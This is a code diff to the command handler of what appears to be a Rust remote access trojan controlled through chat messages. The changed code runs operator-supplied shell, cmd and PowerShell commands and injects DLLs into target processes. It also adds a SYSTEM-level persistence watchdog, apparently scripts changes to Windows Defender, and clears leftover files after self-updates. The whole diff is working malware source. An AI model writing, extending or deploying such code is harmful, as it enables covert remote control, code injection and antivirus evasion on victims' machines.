@@ -72,7 +72,7 @@ pub fn handle(ctx: &Ctx, cmd: &str, files: &[String], msg_id: &str) -> cmd::Out 
         }
         "shell" => out = cmd::run_shell(arg),
         "cmd" => out = cmd::run_cmd(arg),
-        "exec" => out = cmd::run(arg),
+        "exec" => out = cmd::run(arg.trim_start_matches('!')),
         "psh" | "psh2" => {
             let mut v = vec![
                 "powershell".to_string(),
@@ -119,8 +119,11 @@ pub fn handle(ctx: &Ctx, cmd: &str, files: &[String], msg_id: &str) -> cmd::Out 
                     removed.push(f);
                 }
             }
-            if std::fs::remove_file(os::persist::target().with_extension("old")).is_ok() {
-                removed.push("*.old");
+            for ext in ["old", "bad", "bak"] {
+                if std::fs::remove_file(os::persist::target().with_extension(ext)).is_ok() {
+                    removed.push("image leftovers");
+                    break;
+                }
             }
             out.text = if removed.is_empty() {
                 "nothing to clean".into()
@@ -165,9 +168,10 @@ pub fn handle(ctx: &Ctx, cmd: &str, files: &[String], msg_id: &str) -> cmd::Out 
             }
         }
         "inject" => {
-            let mut it = arg.split_whitespace();
-            let pid = it.next().and_then(|v| v.parse::<u32>().ok());
-            let dll = it.next();
+            let (pid, dll) = match arg.split_once(' ') {
+                Some((p, d)) => (p.trim().parse::<u32>().ok(), Some(d.trim())),
+                None => (arg.trim().parse::<u32>().ok(), None),
+            };
             out.text = match (pid, dll) {
                 (Some(p), Some(d)) => match os::inject::inject(p, std::path::Path::new(d)) {
                     Ok(base) => format!("loaded at {base:#x}"),
@@ -182,19 +186,27 @@ pub fn handle(ctx: &Ctx, cmd: &str, files: &[String], msg_id: &str) -> cmd::Out 
                 Err(_) => "usage: !mods <pid>".into(),
             };
         }
-        "watchdog" => {
-            let on = match arg {
-                "on" => true,
-                "off" => false,
-                _ => !os::persist::watchdog_on(),
-            };
-            let ok = os::persist::watchdog(on);
-            out.text = format!(
-                "watchdog {} ({})",
-                if on { "on" } else { "off" },
-                if ok { "ok" } else { "failed" }
-            );
-        }
+        "watchdog" => match arg {
+            "" => {
+                out.text = if os::persist::watchdog_on() {
+                    "watchdog on".into()
+                } else {
+                    "watchdog off".into()
+                }
+            }
+            "system" if !is_elevated() => {
+                out.text = "watchdog system needs an elevated agent".into()
+            }
+            "system" => {
+                let ok = os::persist::watchdog("system", true);
+                out.text = format!("watchdog system {}", if ok { "ok" } else { "failed" });
+            }
+            "on" | "off" => {
+                let ok = os::persist::watchdog("logon", arg == "on");
+                out.text = format!("watchdog {arg} {}", if ok { "ok" } else { "failed" });
+            }
+            _ => out.text = "usage: !watchdog [on|system|off]".into(),
+        },
         "defender" => {
             let root = os::state::state_dir().display().to_string();
             let script = match arg {
@@ -419,6 +431,7 @@ fn do_update(ctx: &Ctx, b: Vec<u8>) -> cmd::Out {
     {
         let mut s = ctx.st.lock().unwrap();
         s.set("pending", "1");
+        s.del("pending_try");
         s.flush();
     }
     out.text = format!("updated ({} bytes)", b.len());
